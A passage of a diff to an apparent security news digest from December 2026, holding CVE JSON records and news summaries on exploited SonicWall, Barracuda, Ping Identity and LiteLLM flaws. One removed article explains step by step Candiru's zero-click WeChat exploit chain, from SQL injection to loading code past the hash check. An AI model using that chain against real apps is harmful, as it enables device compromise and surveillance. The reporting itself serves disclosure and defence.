], "url": "https://lists.apache.org/thread.html/rb5b0e46f179f60b0c70204656bc52fcb558e961cb4d06a971e9e3efb%40%3Cusers.httpd.apache.org%3E" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Release Notes" ], "url": "https://lists.fedoraproject.org/archives/list/package-announce%40lists.fedoraproject.org/message/RMIIEFINL6FUIOPD2A3M5XC6DH45Y3CC/" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Release Notes" ], "url": "https://lists.fedoraproject.org/archives/list/package-announce%40lists.fedoraproject.org/message/WS5RVHOIIRECG65ZBTZY7IEJVWQSQPG3/" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Third Party Advisory" ], "url": "https://security.gentoo.org/glsa/202208-20" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Third Party Advisory" ], "url": "https://security.netapp.com/advisory/ntap-20211029-0009/" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Third Party Advisory" ], "url": "https://tools.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-apache-httpd-pathtrv-LAzg68cZ" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Patch", "Third
-
-### [Critical SonicWall Authentication Bypass Vulnerability Actively Exploited in Attacks](https://news.google.com/rss/articles/CBMijwFBVV95cUxOTE1sY2tybXdDb2JwZ3M3NkF0N250dDNzOUdqcmR0U3hqZFZYZTZDNEtRUnFMZm9fNzEyanRIN0tzdnRmOUw4QXFiZUZ1VWhmQjMtOEtTTWVLQmZOTnFUZF9RY1hlZ3A5bUsxNUpHeUV5ZFkxRkVXVTAzN01KczhkR09OZVY1S3ZyR1FhRF84a9IBlAFBVV95cUxNX1RwMHkyekpTdGJONTFlU3YwaEVlYWFESS1ZaFl5S2E2cUZ1RmVpQ0VDYW9IbF9lMjRJZU1scUpDMWRqb20tTHo2THVKeHVVaUxLUkJjY0pQMTVVQ1VBaUU4Zmh2SWFqbnY4VkRlY2NwMVUzeXRJNXNmdHl0Z1cydEkxOUFhUlFMcDVYbkhmcEFwTlIt?oc=5)
-2026-12-19 · Google News: SonicWall · SonicWall
-Evidence: aggregator · 35 sources · no text
 
 ### [(Shadowserver) CVE-2025-52472 - Confirmed Exploitation](https://vulnerability.circl.lu/vuln/CVE-2025-52472)
 2026-12-19 · CIRCL KEV (exploited CVEs)
@@ -629,6 +1261,10 @@ Evidence: first-party · single source · full text
 
 { "containers": { "adp": [ { "providerMetadata": { "dateUpdated": "2024-08-02T10:28:41.068Z", "orgId": "af854a3a-2127-422b-91ae-364da2661108", "shortName": "CVE" }, "references": [ { "tags": [ "x_transferred" ], "url": "https://github.com/Timorlover/CVE-2023-23333" }, { "tags": [ "x_transferred" ], "url": "http://packetstormsecurity.com/files/174537/SolarView-Compact-6.00-Remote-Command-Execution.html" } ], "title": "CVE Program Container" }, { "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" } }, { "other": { "content": { "id": "CVE-2023-23333", "options": [ { "Exploitation": "poc" }, { "Automatable": "no" }, { "Technical Impact": "total" } ], "role": "CISA Coordinator", "timestamp": "2025-03-26T14:23:52.967733Z", "version": "2.0.3" }, "type": "ssvc" } } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-77", "description": "CWE-77 Improper Neutralization of Special Elements used in a Command (\u0027Command Injection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2025-03-26T18:37:27.035Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "product": "n/a", "vendor": "n/a", "versions": [ { "status": "affected", "version": "n/a" } ] } ], "descriptions": [ { "lang": "en", "value": "There is a command injection vulnerability in SolarView Compact through 6.00, attackers can execute commands by bypassing internal restrictions through downloader.php." } ], "problemTypes": [ { "descriptions": [ { "description": "n/a", "lang": "en", "type": "text" } ] } ], "providerMetadata": { "dateUpdated": "2023-09-06T20:06:34.906Z", "orgId": "8254265b-2729-46b6-b9e3-3dfca2d5bfca", "shortName": "mitre" }, "references": [ { "url": "https://github.com/Timorlover/CVE-2023-23333" }, { "url": "http://packetstormsecurity.com/files/174537/SolarView-Compact-6.00-Remote-Command-Execution.html" } ] } }, "cveMetadata": { "assignerOrgId": "8254265b-2729-46b6-b9e3-3dfca2d5bfca", "assignerShortName": "mitre", "cveId": "CVE-2023-23333", "datePublished": "2023-02-06T00:00:00.000Z", "dateReserved": "2023-01-11T00:00:00.000Z", "dateUpdated": "2025-03-26T18:37:27.035Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.1", "vulnerability-lookup:meta": { "epss": { "cve": "CVE-2023-23333", "date": "2026-12-20", "epss": "0.99291", "percentile": "0.99939" }, "fkie_nvd": { "configurations": [ { "nodes": [ { "cpeMatch": [ { "criteria": "cpe:2.3:o:contec:solarview_compact_firmware:*:*:*:*:*:*:*:*", "matchCriteriaId": "96BF2AF2-67B4-46C9-9BA9-BDEBE805BAF4", "versionEndIncluding": "6.00", "vulnerable": true } ], "negate": false, "operator": "OR" }, { "cpeMatch": [ { "criteria": "cpe:2.3:h:contec:solarview_compact:-:*:*:*:*:*:*:*", "matchCriteriaId": "1B677303-DBF0-44EF-B33C-1C0EAEF82135", "vulnerable": false } ], "negate": false, "operator": "OR" } ], "operator": "AND" } ], "descriptions": [ { "lang": "en", "value": "There is a command injection vulnerability in SolarView Compact through 6.00, attackers can execute commands by bypassing internal restrictions through downloader.php." }, { "lang": "es", "value": "Existe una vulnerabilidad de inyecci\u00f3n de comandos en SolarView Compact hasta la versi\u00f3n 6.00, los atacantes pueden ejecutar comandos eludiendo las restricciones internas a trav\u00e9s de downloader.php." } ], "id": "CVE-2023-23333", "lastModified": "2024-11-21T07:46:00.517", "metrics": { "cvssMetricV31": [ { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" }, "exploitabilityScore": 3.9, "impactScore": 5.9, "source": "nvd@nist.gov", "type": "Primary" } ] }, "published": "2023-02-06T22:15:09.630", "references": [ { "source": "cve@mitre.org", "url": "http://packetstormsecurity.com/files/174537/SolarView-Compact-6.00-Remote-Command-Execution.html" }, { "source": "cve@mitre.org", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/Timorlover/CVE-2023-23333" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "url": "http://packetstormsecurity.com/files/174537/SolarView-Compact-6.00-Remote-Command-Execution.html" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/Timorlover/CVE-2023-23333" } ], "sourceIdentifier": "cve@mitre.org", "vulnStatus": "Modified", "weaknesses": [ { "description": [ { "lang": "en", "value": "CWE-77" } ], "source": "nvd@nist.gov", "type": "Primary" } ] }, "nvd": { "cve": { "affected": [ { "affectedData": [ { "product": "n/a", "vendor": "n/a", "versions": [ { "status": "affected", "version": "n/a" } ] } ], "source": "cve@mitre.org" } ], "configurations": [ { "nodes": [ { "cpeMatch": [ { "criteria": "cpe:2.3:o:contec:solarview_compact_firmware:*:*:*:*:*:*:*:*", "matchCriteriaId": "96BF2AF2-67B4-46C9-9BA9-BDEBE805BAF4", "versionEndIncluding": "6.00", "vulnerable": true } ], "negate": false, "operator": "OR" }, { "cpeMatch": [ { "criteria": "cpe:2.3:h:contec:solarview_compact:-:*:*:*:*:*:*:*", "matchCriteriaId": "1B677303-DBF0-44EF-B33C-1C0EAEF82135", "vulnerable": false } ], "negate": false, "operator": "OR" } ], "operator": "AND" } ], "cveTags": [], "descriptions": [ { "lang": "en", "value": "There is a command injection vulnerability in SolarView Compact through 6.00, attackers can execute commands by bypassing internal restrictions through downloader.php." }, { "lang": "es", "value": "Existe una vulnerabilidad de inyecci\u00f3n de comandos en SolarView Compact hasta la versi\u00f3n 6.00, los atacantes pueden ejecutar comandos eludiendo las restricciones internas a trav\u00e9s de downloader.php." } ], "id": "CVE-2023-23333", "lastModified": "2026-06-17T05:36:54.643", "metrics": { "cvssMetricV31": [ { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" }, "exploitabilityScore": 3.9, "impactScore": 5.9, "source": "nvd@nist.gov", "type": "Primary" }, { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" }, "exploitabilityScore": 3.9, "impactScore": 5.9, "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "type": "Secondary" } ], "ssvcV203": [ { "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "ssvcData": { "id": "CVE-2023-23333", "options": [ { "exploitation": "poc" }, { "automatable": "no" }, { "technicalImpact": "total" } ], "role": "CISA Coordinator", "timestamp": "2025-03-26T14:23:52.967733Z", "version": "2.0.3" } } ] }, "published": "2023-02-06T22:15:09.630", "references": [ { "source": "cve@mitre.org", "url": "http://packetstormsecurity.com/files/174537/SolarView-Compact-6.00-Remote-Command-Execution.html" }, { "source": "cve@mitre.org", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/Timorlover/CVE-2023-23333" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "url": "http://packetstormsecurity.com/files/174537/SolarView-Compact-6.00-Remote-Command-Execution.html" }, { "source": "af854a3a-2127-422b-91ae-364da2661108", "tags": [ "Exploit", "Third Party Advisory" ], "url": "https://github.com/Timorlover/CVE-2023-23333" } ], "sourceIdentifier": "cve@mitre.org", "vulnStatus": "Modified", "weaknesses": [ { "description": [ { "lang": "en", "value": "CWE-77" } ], "source": "nvd@nist.gov", "type": "Primary" }, { "description": [ { "lang": "en", "value": "CWE-77" } ], "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "type": "Secondary" } ] } }, "redhat_vex": { "current_release_date": "2025-05-28T23:26:09+00:00", "cve": "CVE-2023-23333", "id": "CVE-2023-23333", "initial_release_date": "2023-01-01T00:00:00+00:00", "product_status:known_not_affected": "1", "source": "Red Hat CSAF VEX", "status": "final", "title": "CVE-2023-23333", "url": "https://security.access.redhat.com/data/csaf/v2/vex/2023/cve-2023-23333.json", "version": "3" }, "vulnrichment": { "containers": { "adp": [ { "providerMetadata": { "dateUpdated": "2024-08-02T10:28:41.068Z", "orgId": "af854a3a-2127-422b-91ae-364da2661108", "shortName": "CVE" }, "references": [ { "tags": [ "x_transferred" ], "url": "https://github.com/Timorlover/CVE-2023-23333" }, { "tags": [ "x_transferred" ], "url": "http://packetstormsecurity.com/files/174537/SolarView-Compact-6.00-Remote-Command-Execution.html" } ], "title": "CVE Program Container" }, { "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" } }, { "other": { "content": { "id": "CVE-2023-23333", "options": [ { "Exploitation": "poc" }, { "Automatable": "no" }, { "Technical Impact": "total" } ], "role": "CISA Coordinator", "timestamp": "2025-03-26T14:23:52.967733Z", "version": "2.0.3" }, "type": "ssvc" } } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-77", "description": "CWE-77 Improper Neutralization of Special Elements used in a Command (\u0027Command Injection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2025-03-26T14:24:18.820Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "product": "n/a", "vendor": "n/a", "versions": [ { "status": "affected", "version": "n/a" } ] } ], "descriptions": [ { "lang": "en", "value": "There is a command injection vulnerability in SolarView Compact through 6.00, attackers can execute commands by bypassing internal restrictions through downloader.php." } ], "problemTypes": [ { "descriptions": [ { "description": "n/a", "lang": "en", "type": "text" } ] } ], "providerMetadata": { "dateUpdated": "2023-09-06T20:06:34.906Z", "orgId": "8254265b-2729-46b6-b9e3-3dfca2d5bfca", "shortName": "mitre" }, "references": [ { "url": "https://github.com/Timorlover/CVE-2023-23333" }, { "url": "http://packetstormsecurity.com/files/174537/SolarView-Compact-6.00-Remote-Command-Execution.html" } ] } }, "cveMetadata": { "assignerOrgId": "8254265b-2729-46b6-b9e3-3dfca2d5bfca", "assignerShortName": "mitre", "cveId": "CVE-2023-23333", "datePublished": "2023-02-06T00:00:00.000Z", "dateReserved": "2023-01-11T00:00:00.000Z", "dateUpdated": "2025-03-26T18:37:27.035Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.1" } } }
 
+### [Mission Signal | CISA flags three exploited enterprise flaws | Dec 18](https://news.google.com/rss/articles/CBMie0FVX3lxTFBaaTJrY2ZDSENXOFJ2aUNUVWtKNUVUYjhLOUlLUHZfWDhKNFlRS1d6aXBmTDhLbGplLVZVXzItQzhVT2JGeDVBMUpzbEJYQWk4Rks0RklNWjFUT3ByQTAydFlxMEhXR1FqemU5NVM3THdaeWNaV3NZeFpuZw?oc=5)
+2026-12-18 · Google News: SonicWall · SonicWall
+Evidence: aggregator · aggregator only · no text
+
 ### [Critical Node.js 26 JSON.parse vulnerability (CVE-2026-143945) enables unauthenticated remote code execution](https://orca.security/resources/blog/critical-node-js-26-json-parse-vulnerability-cve-2026-143945-enables-unauthenticated-remote-code-execution/)
 2026-12-18 · Orca Security Blog · Orca Security
 Evidence: first-party · 4 sources · full text
@@ -760,6 +1396,10 @@ He noted, “the exposure is sharpest where outsiders already have administrator
 Evidence: press · single source · no text
 
 ### [SonicWall’s critical SMA 1000 flaw lets attackers skip login. Don’t skip the update.](https://news.google.com/rss/articles/CBMiREFVX3lxTE9tcWY5TldKUWJXTUZBWWN0TDFuTFpsQ1o1bE5MV1JncC1lRm9aV2NOSW91MEM5bEJFVktBY21NcnVEb1ll?oc=5)
+2026-12-18 · Google News: SonicWall · SonicWall
+Evidence: aggregator · aggregator only · no text
+
+### [Warning: Critical Authentication Bypass Vulnerability in SonicWall SMA 1000 Series, Patch Immediately!](https://news.google.com/rss/articles/CBMiugFBVV95cUxQdktiNGZoY0lOX1J1cE8zOWJ5QXJ4WmtaVktieTdCWmYzT1ZfU2dpbmE1aDQxd3BJLUdDRzdkNlRHWmlaUXpsLWJVODFtdVBDck11Z3lWdnpYd0VVVVRxdzN5cmM2OUQzOUxQV20wSmhHTDJZQlUwVlEwRDF6TUlOSmlwUFRTQlRycUQ3WEo3eXY4dElMWkVDeU5zUXFwMEFUUDlod3RxQ0lXdm5lUDFSbVlPN1NHUDZ5dFE?oc=5)
 2026-12-18 · Google News: SonicWall · SonicWall
 Evidence: aggregator · aggregator only · no text
 
@@ -1303,108 +1943,6 @@ Other government agencies, like France’s national Computer Emergency Response 
 
 Internet-exposed asset tracking firm Censys has observed roughly 132,000 hosts running Cisco Secure Firewall ASA or FTD Software on December 16, with about 30% of them in the US.
 
-### [Attackers exploit Barracuda ESG flaw to gain root access, delete log entries (CVE-2026-151754)](https://www.helpnetsecurity.com/2026/12/18/barracuda-esg-flaw-exploited-cve-2026-151754/)
-2026-12-18 · Help Net Security · Barracuda
-Evidence: press · 3 sources · full text
-
-> Patching won’t remove what attackers left behind “Applying the patch prevents further exploitation of this vulnerability, but it does not remove files or configuration changes...
-
-A flaw (CVE-2026-151754) that lets unauthenticated attackers run commands on Barracuda Email Security Gateway (ESG) appliances through the devices’ own log files has been exploited in the wild, Barracuda confirmed in a security advisory.
-
-The fix for the flaw, which has a CVSS score of 9.2, arrived on Wednesday. The company has “identified exploitation activity affecting a limited number of ESG appliances,” but did not say how many customers were compromised or who might be behind the attacks.
-
-“A component of the ESG web interface does not enforce authentication and handles data from the appliance’s own log files without the proper safeguards. An attacker who can reach the web interface can place crafted content into those logs and then trigger the vulnerable component, causing the appliance to execute arbitrary commands,” the company wrote.
-
-Admins who installed the ESG updates from early November should not assume they are protected, since those patches do not address this flaw.
-
-Mandiant, which reported the vulnerability, traced it to a web endpoint that processes mail logs and does not neutralize special characters in logged mail metadata.
-
-“An unauthenticated attacker can execute operating-system commands as the ESG web worker,” the security firm noted in its disclosure, adding that the privileges installed on the appliance may let an attacker escalate to root.
-
-No patch for older firmware
-
-Patch BNSF-40690 is available for firmware 9.2.x, 9.3.x and 9.4.x. Barracuda pushed it to devices with auto-patching turned on, and other customers will have to install it manually. There will be no patch for 9.1.x and older versions, so those customers must upgrade to firmware 9.4.0.033.
-
-“No other Barracuda products are known to be affected by this vulnerability,” the company stated.
-
-Admins should limit access to the ESG web interface to trusted networks, the vendor advises. Appliances that can’t be reached from the internet are less exposed, though Barracuda stresses that this does not solve the problem.
-
-Patching won’t remove what attackers left behind
-
-“Applying the patch prevents further exploitation of this vulnerability, but it does not remove files or configuration changes an attacker may already have made on an appliance,” Barracuda cautioned. The company is reaching out to customers whose appliances show signs of compromise.
-
-“Customers who observe unexpected files, unexpected scheduled tasks, or unexplained gaps in appliance logs, or who believe their appliance may have been compromised, should contact Barracuda Support immediately,” it urged.
-
-On Thursday, CISA added the flaw to its Known Exploited Vulnerabilities catalog and gave federal civilian agencies three days to patch it.
-
-“Do not wait for CISA’s due date,” security firm Rescana warned. “Where the patch is not already applied, copy each appliance’s logs to a separate system before you patch it,” the company advised. “Do not let that step delay the patch.”
-
-### [Commercial spyware vendor Candiru Used Zero-Click Exploit to Target WeChat Android Users](https://securityaffairs.com/205878/malware/commercial-spyware-vendor-candiru-used-zero-click-exploit-to-target-wechat-android-users.html)
-2026-12-18 · Security Affairs
-Evidence: press · 4 sources · full text
-
-> After Citizen Lab disclosed the exploit on October 1, 2026, Tencent blocked the attack on its servers and released updates to fix several app vulnerabilities
-
-Citizen Lab uncovers Candiru’s zero-click WeChat exploit and warns that AI could reshape the mercenary spyware industry.
-
-The commercial spyware vendor Candiru developed BADFRIEND, a zero-click exploit targeting the Android version of WeChat, according to a report by Citizen Lab researchers Bill Marczak, John Scott-Railton and Samantha Caplan. The exploit uses WeChat’s friend-request feature to gain full access to the app.
-
-Zero-click means victims don’t need to click a link or approve anything. Simply opening WeChat or bringing it to the foreground was enough to trigger the attack. The attackers exploited flaws in the app’s logic, rather than memory corruption, to run their code with the app’s full privileges.
-
-The researchers discovered the exploit by accident. In late September 2026, while tracking Candiru’s infrastructure for their AdFection report, they found an Israeli IP address with port 8001 open. It hosted a page titled “WeChat Server” that appeared to be a control panel for the exploit. Its design also suggested it may have been quickly built with AI assistance, an unusual security mistake for a spyware vendor that depends on keeping its operations hidden.
-
-“The panel appeared to allow any visitor to fire the exploit at any WeChat number, though we did not test this functionality. Fortunately, the panel made available significant logs, from which the exploited bugs were largely apparent.” reads the report. “We tested the full exploit chain end-to-end against version 8.0.79 of the WeChat app from WeChat’s website, as well as version 8.0.77 from the Google Play store, and successfully achieved execution of an APK file we crafted.”
-
-Citizen Lab thinks a Candiru customer probably didn’t use this server. It may have served development, testing or product demonstrations. The logs show the exploit targeted numbers in Israel, Finland, China, and Yemen.
-
-The chain uses two bugs on WeChat’s servers and four in the Android app, and one of the four comes from a third-party library. The server bugs are a URL validation flaw and an XML attribute injection flaw. The app bugs are two SQL injections, one in the friend request flow and one in the SQLCipher library, plus a path traversal in the download code and a logic error in hash verification. An SQL injection tricks an app into running database commands hidden inside ordinary text.
-
-The attack works in six steps.
-
-First, the attacker changes their public profile picture URL to include special quote characters. WeChat’s server accepts the URL without properly filtering them.
-
-Second, the attacker sends the victim a friend request. WeChat includes the unfiltered URL in an XML message sent to the victim’s device. The special characters allow the attacker to add a second username field. Android accepts both fields and uses the second one.
-
-Third, WeChat’s app uses this value directly in a database query. Although the code appears to try to clean the input, the function actually returns the original value without making any changes. This allows the attacker to exploit a function in SQLCipher, the database encryption library used by the app.
-
-Fourth, SQLCipher fails to properly check another input value, allowing a second injection. The attacker can then add entries to database tables that control WeChat’s code downloader. These entries tell the app to download three files from an attacker-controlled server. SQLCipher fixed the underlying issue in version 4.15.0 on April 28, 2026 (CVE-2026-51936), but WeChat was still using an older version.
-
-Fifth, the downloads start when the victim opens WeChat or brings it to the foreground. The downloader does not properly check file paths, allowing the attacker to place files anywhere inside the app’s storage and overwrite existing files. Another flaw skips the MD5 integrity check when Android reports a download error. The attacker’s server sends a file-size value larger than the actual file, making a completed download appear to have failed. The downloaded files install a malicious version of XWeb, WeChat’s custom web browser component.
-
-Sixth, WeChat must load the malicious XWeb version for the attack to work. This does not happen automatically on a newly installed app with a new account. However, it can happen once the user has opened a WeChat mini app, which activates a setting on the server. Citizen Lab found no evidence that WeChat later disables this setting. Android also allows dynamically loaded code to run without requiring it to have the same digital signature as the main app. This allows the attacker’s code to execute.
-
-Google Play builds of WeChat comply with Google’s policy against automatic XWeb updates from outside the store. They were still vulnerable, because they kept the code that loads XWeb. The researchers tested the full chain against version 8.0.79 from WeChat’s website and version 8.0.77 from Google Play, and they achieved execution of an APK file they crafted. They couldn’t retrieve the later stages from the attacker’s server, which may have held privilege escalation exploits.
-
-Then the report turns to something bigger.
-
-“The visual design of the WeChat panel and the incredibly verbose nature of its logging raises the possibility that this implementation of the exploit chain may have been AI assisted. To our knowledge, this is the first public signal that well-known mercenary spyware companies are using LLMs.” continues the report.”
-
-The authors can’t say how much AI helped Candiru find or chain the bugs. The complex interplay among several bugs makes it plausible, and some frontier-level cyber capabilities reach vetted individuals, which suggests spyware vendors got in too.
-
-Frontier tools help defenders, who can audit new attack surfaces quickly and rebuild exploit chains from incomplete data. They also help vendors. Companies with access can research apps outside their expertise faster, and they may start building chains for many less popular apps that didn’t pay off before.
-
-The report also expects lower barriers to entry. Smaller firms that couldn’t compete with NSO Group and Paragon can fill gaps in their chains more easily and look for substitutes for patched bugs, which may fragment the industry. Attackers may also use AI to dodge attribution, for example by generating implants per customer or per victim.
-
-Longer term, the authors expect spyware makers to target on-device and cloud AI services at every stage, from reconnaissance to exfiltration. That could include model-in-the-loop exploitation, private inference such as Apple’s Private Cloud Compute, and user-installed agents. They also expect more use of patch gaps, with AI helping to turn known bugs into working exploits, as with the Coruna and DarkSword kits that governmental and criminal groups already use.
-
-Most governments cannot develop advanced zero-click spyware on their own. They usually buy it from commercial spyware companies, accepting the risks of exposure, loss of control over sensitive data and poor security practices. Poland recently found that NSO Group could access all the data stolen from its targets.
-
-The researchers expect more governments to use large language models (LLMs) to help develop and operate spyware, from designing malicious software to analysing collected data. This could increase demand for individual exploits and modular spyware components rather than complete, ready-to-use products.
-
-This change could also make it harder for researchers to track the spyware industry. Today, many governments rely on a small number of vendors, so discovering one server or piece of evidence can help identify other customers and operations. If more companies enter the market, these connections will become harder to establish. Researchers may find fewer cases and struggle to determine whether an infection involves a spyware vendor or one of its customers. This could weaken investigations, legal action and public efforts to hold those responsible accountable.
-
-Citizen Lab says the early use of AI by spyware companies creates an opportunity for researchers, as vendors may make security mistakes while adopting these tools. Candiru’s exposed control panel is an example. Researchers also used AI models to analyse WeChat’s Android app and write scripts to reproduce some of its flaws.
-
-The report urges defenders to use AI to find vulnerabilities and expose tools that spyware companies could sell. It also highlights the need for developers to fix input-handling weaknesses, keep third-party libraries updated and add stronger security controls. WeChat and Weixin have more than 1.4 billion monthly active users. After Citizen Lab disclosed the exploit on October 1, 2026, Tencent blocked the attack on its servers and released updates to fix several app vulnerabilities.
-
-“WeChat’s multiple parsing and sanitization failures show the need to implement best practices regarding string sanitization.” concludes the report. “Additionally, WeChat’s inclusion of an out-of-date version of SQLCipher emphasizes the need for developers to track upstream libraries closely for security updates, especially in the AI age where vulnerability discovery will only accelerate.”
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, Candiru)
-
 ### [Critical LiteLLM Proxy Flaws Enable Admin Takeover and AI Provider API Key Theft](https://thehackernews.com/2026/12/critical-litellm-proxy-flaws-enable.html)
 2026-12-18 · The Hacker News
 Evidence: press · 2 sources · full text
@@ -1477,6 +2015,10 @@ With the captured master key and two of the proxy's documented admin features, a
 
 For deployments that ran exposed, the researchers suggest checking edge logs and LiteLLM spend logs, including the api_base and call_type fields, for unexpected entries, and rotating the master key, provider API keys and other secrets in the proxy's environment if compromise is suspected.
 
+### [Critical SonicWall Vulnerability Lets Attackers Gain Unauthorized Access to Appliances](https://news.google.com/rss/articles/CBMiZkFVX3lxTFBzb1BTNXlOLUdMdFdPZUw2VkRRRUt1Yzd2ZjJKMHMtS3ZqOVdKSmxEdmM3ejByVFBsYTFmSE9UX1Q5bjc2ZUN5LWdnZ2xRUnZVRGU0eXF2XzZJSGZ2QUphMDZjZnFIQdIBa0FVX3lxTE5SdE5hX3RTWjFhNnI2Sm1kZFhpTDJjOE9GSWJRaW5JVU5OcVFMSTducEF2R0QxUHppWkhwb1lvUEc3TFdSM1c1cFBzUXlVNHd1WklwU21ndjFCYUNNZ2lUQmxweFJxeU04Q0R3?oc=5)
+2026-12-18 · Google News: SonicWall · SonicWall
+Evidence: aggregator · aggregator only · no text
+
 ### [CISA Adds 10 Known Exploited Vulnerabilities to Catalog](https://www.cisa.gov/news-events/alerts/2026/12/18/cisa-adds-10-known-exploited-vulnerabilities-catalog)
 2026-12-18 · CISA Advisories
 Evidence: first-party · single source · full text
@@ -1512,36 +2054,6 @@ Binding Operational Directive (BOD) 26-04: Prioritizing Security Updates Based o
 While BOD 26-04 applies only to FCEB agencies, CISA encourages all organizations to adopt risk-based vulnerability management and prioritize remediation of KEV Catalog vulnerabilities. CISA will continue to add vulnerabilities to the catalog that meet the specified criteria.
 
 Aware of an exploited vulnerability not currently listed in the KEV Catalog? Submit it for potential addition through CISA’s KEV Nomination Form. Potential KEV additions must have a CVE ID, evidence of exploitation, and clear mitigation guidance.
-
-### [Critical Ping Identity Vulnerability Exploited in Attacks](https://www.securityweek.com/critical-ping-identity-vulnerability-exploited-in-attacks/)
-2026-12-18 · SecurityWeek · Ping Identity
-Evidence: press · single source · full text
-
-> The US cybersecurity agency CISA on Thursday warned that a critical-severity vulnerability in Ping Identity PingAM servers has been exploited in the wild
-
-The US cybersecurity agency CISA on Thursday warned that a critical-severity vulnerability in Ping Identity PingAM servers has been exploited in the wild.
-
-Formerly ForgeRock Access Management, PingAM is a centralized access management server that provides authentication, authorization, single sign-on (SSO), and federation capabilities.
-
-Tracked as CVE-2026-133146 (CVSS score of 9.5), the exploited flaw is described as an improper validation issue.
-
-It affects default, unhardened self-hosted PingAM installations, including standalone PingAM deployments with PingIDM or ForgeOps configurations, when self-service registration is exposed in the top-level realm.
-
-An attacker could exploit the security weakness to register a username matching a reserved identity, gaining temporary elevated access.
-
-PingAM versions 7.0.0 to 7.0.2, 7.1.0 to 7.1.4, 7.2.0 to 7.2.2, 7.3.0 to 7.3.3, 7.4.0 to 7.4.2, 7.5.0 to 7.5.3, 8.0.0 to 8.0.2, and 8.1.0 to 8.1.1 are affected. No fixed release has been publicly confirmed, as Ping Identity’s advisory requires a support login.
-
-Advertisement. Scroll to continue reading.
-
-On Thursday, CISA added CVE-2026-133146 to its Known Exploited Vulnerabilities (KEV) catalog, urging federal civilian agencies to address it by December 20 and to perform forensic triage, in line with BOD 26-04’s requirements.
-
-The agency has not provided details on the observed exploitation attempts and does not identify the threat actors behind the activity.
-
-Earlier this month, CISA warned that two other critical vulnerabilities in Ping Identity’s products, CVE-2026-80325 and CVE-2026-80326, were being exploited in attacks targeting PingIDM servers.
-
-This week, CISA expanded its KEV list with over two dozen vulnerabilities, including VMware vCenter, OnlyOffice Workspace, SAP NetWeaver, Cisco ASA, Fortinet FortiWeb, Microsoft, Barracuda ESG, and Drupal bugs.
-
-While BOD 26-04 applies only to federal agencies, all organizations should review CISA’s KEV list and prioritize patching the vulnerabilities it identifies. The agency recommends discontinuing vulnerable products when patching is not possible.
 
